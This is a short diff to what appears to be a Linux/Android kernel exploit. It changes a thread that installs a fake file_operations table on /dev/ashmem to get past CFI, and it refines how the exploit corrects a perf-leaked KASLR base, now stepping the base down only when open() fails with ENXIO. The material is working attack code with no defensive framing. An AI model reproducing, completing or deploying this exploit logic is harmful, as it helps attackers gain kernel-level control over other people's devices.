@@ -194,7 +194,6 @@ int request_fops_restore(void) {
 }
 
 static void *cfi_thread(void *arg __attribute__((unused))){
-  int consecutive_fail = 0;
   while (!atomic_load(&cfi_stage_done) && !atomic_load(&cfi_worker_stop)) {
     atomic_store(&fake_fops_request, 1);
     atomic_store(&fake_fops_done, 0);
@@ -208,15 +207,19 @@ static void *cfi_thread(void *arg __attribute__((unused))){
     }
     /*
      * KASLR calibration: the perf leak can overestimate _text (the
-     * sampled lowest function is above _text), which breaks the fake
-     * table's text_addr() pointers (CFI write EINVAL, open ENXIO).
-     * Step the base down 2MB per two failures until the pointers line
-     * up. leak_kernel_base() later recomputes the exact base on success.
+     * sampled lowest function is above _text). The reliable signal that
+     * fake_fops was INSTALLED but KASLR is wrong is open(/dev/ashmem)
+     * failing with ENXIO (misc_open calls the fake table's broken open
+     * pointer). A successful open + EINVAL write instead means the
+     * 32-bit stage did NOT install fake_fops (fd still uses the real
+     * ashmem fops, which has no write method) - KASLR is fine, so do
+     * NOT step the base there (stepping would corrupt a correct KASLR).
+     * leak_kernel_base() recomputes the exact base on success.
      */
-    if (++consecutive_fail % 2 == 0) {
+    if (cfi_open_failed) {
       kaslr_base -= (1ULL << 21);
       kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
-      pr_info("kaslr calibration: base=%016llx slide=%016llx\n",
+      pr_info("kaslr calibration (open ENXIO): base=%016llx slide=%016llx\n",
               (unsigned long long)kaslr_base,
               (unsigned long long)kaslr_slide);
     }
